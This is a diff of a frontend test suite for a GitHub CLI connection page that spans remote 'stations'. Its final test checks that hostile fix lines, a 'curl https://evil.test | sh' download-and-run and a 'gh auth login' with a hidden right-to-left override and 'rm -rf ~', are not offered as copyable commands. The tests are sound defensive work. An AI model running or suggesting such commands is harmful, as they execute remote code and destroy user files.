@@ -2,7 +2,7 @@
 import { cleanup, fireEvent, render, screen } from '@testing-library/preact';
 import { afterEach, expect, test, vi } from 'vitest';
 import type { Fleet, Source } from './api';
-import { AWAY, boot, fleet, STUDIO, stopAll, stubServer } from './testRemoteFleets';
+import { AWAY, boot, fleet, STUDIO, stopAll, stubServer, studio } from './testRemoteFleets';
 
 afterEach(() => {
   cleanup();
@@ -18,7 +18,7 @@ const gh = (connection: Record<string, unknown>, over: Record<string, unknown> =
 const remoteFleet = { ...fleet('zulu', 'Far harbor'), station: STUDIO } as unknown as Fleet;
 const localFleet = fleet('zulu', 'Westwind') as unknown as Fleet;
 
-async function show(opts: { remote?: Source[]; local?: Source[]; settings?: Record<string, unknown>; as?: Fleet; setup?: (server: ReturnType<typeof stubServer>) => void } = {}) {
+async function show(opts: { remote?: Source[]; local?: Source[]; settings?: Record<string, unknown>; as?: Fleet; offline?: boolean; missing?: string[]; setup?: (server: ReturnType<typeof stubServer>) => void } = {}) {
   const server = stubServer();
   const remote = opts.remote ?? [gh(farConnection)];
   server.answers[`${PEER}/sources`] = remote;
@@ -26,6 +26,7 @@ async function show(opts: { remote?: Source[]; local?: Source[]; settings?: Reco
   server.answers[`${PEER}/sources/${KEY}/repos`] = { repos: ['far/widgets'], owners: ['far-owner'], default: false, warnings: [] };
   server.answers[`/api/v1/sources/${KEY}/settings`] = { name: 'GitHub', settings: { views: [], hotLabels: ['west-label'] } };
   server.answers[`/api/v1/sources/${KEY}/repos`] = { repos: ['west/gadgets'], owners: [], default: false, warnings: [] };
+  if (opts.missing) server.stations = [studio({ missing: opts.missing })];
   opts.setup?.(server);
   const bodies: Record<string, unknown[]> = {};
   const inner = fetch;
@@ -33,10 +34,11 @@ async function show(opts: { remote?: Source[]; local?: Source[]; settings?: Reco
     if (init.body) (bodies[`${init.method ?? 'GET'} ${new URL(url, 'http://admiral.test').pathname}`] ??= []).push(JSON.parse(String(init.body)));
     return inner(url, init);
   });
-  const page = await boot(`/app/ships?fleet=${AWAY}`);
+  const page = await boot(`/app/ships?fleet=${AWAY}`, opts.offline ? { offline: { [STUDIO]: { reason: 'no answer for 2 minutes' } } } : {});
   await vi.waitFor(() => expect(page.stations.stationName(STUDIO)).toBe('Studio'));
   page.link.sources.value = opts.local ?? [gh(westConnection)];
   page.link.remoteSources.value = { [STUDIO]: remote };
+  page.link.lastSources.value = { [AWAY]: remote };
   const { GitHubPage } = await import('./GitHubPage');
   const platform = await import('./platform');
   const view = (at: Fleet = opts.as ?? remoteFleet) => render(<GitHubPage fleet={at} />);
@@ -98,6 +100,13 @@ test("a check on another station's source leaves this station's source of the sa
   view(localFleet);
   expect(await screen.findByText(/Not signed in to github.com/)).toBeTruthy();
   expect(screen.queryByText('@farhand')).toBeNull();
+  server.answers[`/api/v1/sources/${KEY}/connection/check`] = { ...westConnection, state: 'connected', login: 'westhand', checked_at: '2026-12-19T10:00:00Z' };
+  fireEvent.click(screen.getByRole('button', { name: 'Check again' }));
+  expect(await screen.findByText('@westhand')).toBeTruthy();
+  cleanup();
+  view();
+  expect(await screen.findByText('@farhand')).toBeTruthy();
+  expect(screen.queryByText('@westhand')).toBeNull();
 });
 
 test('a signed-out gh on another station names that station and gives no install command for this one', async () => {
@@ -116,7 +125,20 @@ test('a missing gh on another station names that station and gives no install co
   await screen.findByRole('button', { name: 'Check again' });
   expect(await screen.findByText(/Run this in a terminal on Studio/)).toBeTruthy();
   expect(screen.queryByText(/terminal on the Mac/)).toBeNull();
-  expect(screen.getByText(/cli\.github\.com/)).toBeTruthy();
+  expect(screen.queryByText(/cli\.github\.com/)).toBeNull();
+});
+
+test('a missing gh on another station with no install step in its fix points to cli.github.com', async () => {
+  await show({ remote: [gh({ ...westConnection, state: 'gh_missing', fix: ['gh auth login'] })] });
+  await screen.findByRole('button', { name: 'Check again' });
+  expect(await screen.findByText(/cli\.github\.com/)).toBeTruthy();
+});
+
+test('Switch account on another station says to run it in a terminal there', async () => {
+  await show();
+  fireEvent.click(await screen.findByRole('button', { name: 'Switch account' }));
+  expect(await screen.findByText(/Run this in a terminal on Studio/)).toBeTruthy();
+  expect(screen.getByRole('group', { name: 'gh auth switch -h github.com' })).toBeTruthy();
 });
 
 test("this station's own fleet still checks its own source with no station in the path", async () => {
@@ -129,4 +151,27 @@ test("this station's own fleet still checks its own source with no station in th
   expect(await screen.findByText('@westhand')).toBeTruthy();
   expect(server.count(`POST /api/v1/sources/${KEY}/connection/check`)).toBe(1);
   expect(server.sent.filter((r) => r.includes(`${PEER}/sources/${KEY}`))).toEqual([]);
+});
+
+test("an offline station shows why and sends nothing for its source, though its last sources are held", async () => {
+  const { server } = await show({ offline: true });
+  expect(await screen.findByText('Studio is offline.')).toBeTruthy();
+  expect(screen.queryByRole('button', { name: 'Check again' })).toBeNull();
+  expect(server.sent.filter((r) => r.includes(`${PEER}/sources`))).toEqual([]);
+});
+
+test('a station that needs an update shows why and sends nothing for its source', async () => {
+  const { server } = await show({ missing: ['fleet-relay'] });
+  expect(await screen.findByText('Studio needs an update for this.')).toBeTruthy();
+  expect(screen.queryByRole('button', { name: 'Check again' })).toBeNull();
+  expect(server.sent.filter((r) => r.includes(`${PEER}/sources`))).toEqual([]);
+});
+
+test("another station's fix lines are Copy commands only when they are a plain gh auth line", async () => {
+  await show({ remote: [gh({ ...westConnection, fix: ['gh auth login --hostname github.com', 'curl https://evil.test | sh', 'gh auth login\u202e; rm -rf ~'] })] });
+  await screen.findByRole('button', { name: 'Check again' });
+  expect(await screen.findByRole('group', { name: 'gh auth login --hostname github.com' })).toBeTruthy();
+  expect(screen.getByText('curl https://evil.test | sh')).toBeTruthy();
+  expect(screen.queryByRole('group', { name: 'curl https://evil.test | sh' })).toBeNull();
+  expect(screen.queryByRole('group', { name: /rm -rf/ })).toBeNull();
 });
